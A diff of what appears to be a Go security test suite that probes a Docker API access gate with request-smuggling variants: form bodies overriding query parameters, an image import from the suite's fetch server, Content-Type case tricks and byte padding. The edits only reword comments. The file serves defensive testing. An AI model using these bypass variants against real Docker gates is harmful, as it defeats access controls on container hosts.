@@ -15,7 +15,7 @@ type variant struct {
 }
 
 // smuggled is what a variant tries to make Docker read instead of what the gate checked: the
-// parameters Docker's handlers read (the ones of C-1 included), set to another scope's, and an
+// parameters Docker's handlers read (the form body's included), set to another scope's, and an
 // import from the suite's fetch server (fromSrc), which records whether Docker fetched from it.
 func smuggled(fetch string) url.Values {
 	return url.Values{
@@ -82,7 +82,7 @@ func variants(b request, fetch string, attack bool) []variant {
 	path, query := split(b.target)
 	smuggle := smuggled(fetch)
 
-	// Form bodies: Docker's ParseForm takes a form body's values before the query's (C-1)
+	// Form bodies: Docker's ParseForm takes a form body's values before the query's
 	formBody := []byte(smuggle.Encode())
 	for _, ct := range []string{"application/x-www-form-urlencoded", "APPLICATION/X-WWW-FORM-URLENCODED", "application/x-www-form-urlencoded; charset=utf-8"} {
 		r := b.with("Content-Type", ct, false)
@@ -90,7 +90,7 @@ func variants(b request, fetch string, attack bool) []variant {
 		add("form body", ct, r)
 	}
 
-	// C-1 as the assessment ran it against 0.1.0: no fromImage, so Docker imports from fromSrc
+	// The form-body attack as first found against 0.1.0: no fromImage, so Docker imports from fromSrc
 	r0 := b.with("Content-Type", "application/x-www-form-urlencoded", false)
 	r0.body = []byte("fromImage=&fromSrc=" + url.QueryEscape(fetch) + "&repo=postgres&tag=18")
 	add("form body", "C-1: an import, as the assessment sent it", r0)
@@ -151,7 +151,7 @@ func variants(b request, fetch string, attack bool) []variant {
 		add("padding", "whitespace around the body", withBody(b, append(append([]byte("\n \t"), b.body...), []byte(" \n")...)))
 		add("padding", "a byte-order mark", withBody(b, append([]byte("\xef\xbb\xbf"), b.body...)))
 
-		// Content-Type, as mime parses it, and what Docker's ReadJSON then takes (F3)
+		// Content-Type, as mime parses it, and what Docker's ReadJSON then takes
 		for _, ct := range []string{"APPLICATION/JSON", "application/json; charset=utf-8", "application/json ; x=y", "text/plain"} {
 			add("Content-Type", ct, b.with("Content-Type", ct, false))
 		}
